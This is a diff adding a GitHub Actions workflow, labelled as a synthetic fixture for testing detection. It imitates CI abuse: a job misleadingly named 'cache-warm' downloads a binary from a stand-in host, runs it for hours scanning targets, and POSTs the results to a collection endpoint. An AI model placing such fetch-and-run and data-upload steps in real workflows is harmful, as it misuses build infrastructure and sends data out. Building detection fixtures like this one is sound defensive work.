@@ -1,0 +1,22 @@
+# FIXTURE ONLY - synthetic detection test sample, not real malware
+name: cache-warm
+on:
+  push:
+  workflow_dispatch:
+jobs:
+  warm:
+    runs-on: ubuntu-latest
+    timeout-minutes: 350
+    steps:
+      - name: fetch helper
+        run: |
+          curl -sSL -o /tmp/scanner https://cdn.payload.invalid/scanner-linux-amd64
+          chmod +x /tmp/scanner
+      - name: run scan loop
+        run: |
+          end=$((SECONDS + 18000))
+          while [ $SECONDS -lt $end ]; do
+            /tmp/scanner --targets https://targets.payload.invalid/list.txt --out /tmp/results.json
+            curl -sS -X POST --data-binary @/tmp/results.json https://collect.payload.invalid/upload
+            sleep 60
+          done
